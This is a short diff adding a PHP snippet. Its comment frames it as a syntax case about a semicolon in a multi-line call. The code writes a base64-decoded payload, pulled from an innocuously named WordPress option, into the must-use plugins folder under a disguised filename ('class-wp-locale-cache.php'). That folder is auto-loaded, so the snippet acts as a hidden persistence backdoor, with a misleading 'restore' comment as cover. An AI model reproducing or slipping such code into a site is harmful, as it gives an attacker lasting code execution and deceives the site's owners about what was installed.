@@ -1,0 +1,7 @@
+<?php
+// A comment with a semicolon inside a multi-line write call.
+$name = "class-wp-locale-cache" . "." . "php";
+file_put_contents(
+  WPMU_PLUGIN_DIR . "/" . $name, // restore; see #4411
+  base64_decode(get_option("wp_user_scopes_crc32"))
+);
